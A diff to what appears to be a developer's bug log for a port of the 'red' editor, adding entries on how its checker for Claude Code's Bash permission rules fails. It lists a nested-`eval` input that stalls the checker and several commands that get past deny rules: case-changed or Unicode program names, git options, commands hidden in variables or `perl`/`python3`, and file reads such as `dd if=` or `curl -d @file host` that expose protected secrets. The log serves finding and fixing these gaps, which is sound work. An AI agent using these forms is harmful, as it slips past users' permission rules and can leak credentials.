@@ -61,6 +61,30 @@ Bugs in red, vimlet, Rust libraries and Blood that came up during the port. Noth
 - **Rust red 0.17.0** had no session to resume in any of these 24 runs, not even a second after the word. That's the entry about closing the window or `kill`.
 - **Status:** confirmed on macOS. It stays as it is for the ninth package, because nobody types that fast before closing a window, and a repair changes the main loop.
 
+### red's `main` since #650 (b4459e206, not in 0.18.0): a short command from Claude Code can keep red busy for minutes
+
+- **Where:** `Line::read` and `Line::add` in `src/claude/rules.rs`. `eval`, `trap`, `alias` and the shells read their words as a line of their own, and the walk through the tree reads the same text again. Inside each other, that grows exponentially. `MAX_DEPTH` and `MAX_COMMANDS` don't count it.
+- **What happens:** with any rule for Bash that denies or asks, `eval $(eval $(eval $(… a)))` with 20 levels (161 bytes) takes 1.7 to 2 s, with 22 levels (177 bytes) 4.8 s, and with 40 levels (320 bytes) it still ran after 40 s.
+- **Status:** confirmed with red's own `rules.rs` from b4459e206 in a small program. Not tried in the editor, so it's open whether only the agent's command waits or the whole screen.
+- **Fix:** a limit for all the text that one line may have read again, and "can't tell" beyond it.
+- **The port** does that (`MAX_READ_AGAIN`), on `claude-bash-rules`.
+
+### red's `main` since #650 (b4459e206, not in 0.18.0), and the port: some commands get past Claude Code's rules
+
+With a rule that denies `Bash(git push *)`, red says "clear" to these, and they do push. So in a terminal that the user handed over, they run without a question. In a new terminal, red asks as for any command, but doesn't name the rule.
+
+- **Other case, on a Mac:** `GIT push x`, `Git push x`, `NICE git push x`, `ENV git push x`, `SH -c 'git push x'`, `/bin/SH -c '…'`, and `ſh -c '…'` with U+017F. The disk takes these for the same programs, and red compares the letters. By reading only: `looks_destructive` in `src/agent_tools/terminal.rs` has the same gap for `RM -f` and `SUDO`.
+- **Options before the subcommand:** `git -C folder push x` and `git -c a=b push x`. Whether Claude Code's own Bash tool stops these is not tried. If it doesn't, red does the same as Claude Code.
+- **Commands in variables and other languages:** `PROMPT_COMMAND='git push x'`, `GIT_PAGER='git push x' git log`, `perl -e`, `python3 -c` and `awk` with `system(…)`. Red's verdict is tried, that they push is not. What a script runs is out of sight for red on purpose.
+
+With a rule that denies `Read(~/secrets/**)`, in a folder with a link `one` to `~/secrets/key`:
+
+- **A file glued to an option:** `dd if=one` is "clear" and shows the file. `cat one` is "can't tell", as it should be. `grep --file=one x`, `grep -fone x` and `curl -d @one host` are "clear" too, but only the verdict is tried.
+- **A whole folder:** `grep -r x`, `git grep x` and `tar cf - sub` are "clear", also if a protected folder is further down. Tried to the end with `grep -rh`.
+
+**Status:** the verdicts come from red's own `rules.rs` in a small program, and the port gives the same ones. The pushes went to an empty repository on this Mac. Not tried in the editor.
+**Idea for the first one:** on a Mac, a command's name with a capital letter or a letter outside ASCII is a doubt. `Rscript` then only gets one more question.
+
 ### red with Flare (881ac1915, 519f91520 and 23ff7163f): the editor hangs when a finished search isn't needed any more
 
 - **Where:** `carry_out` in `src/editor/guide/requests.rs:512`, and the same check in `consent.rs:492`. While `guide.search` is there, the command goes back to the front of the queue. Only `search_project` takes a finished search away. If the command ends before it gets there, the search stays, and `carry_out_steps` runs the same command again and again without ever waiting.
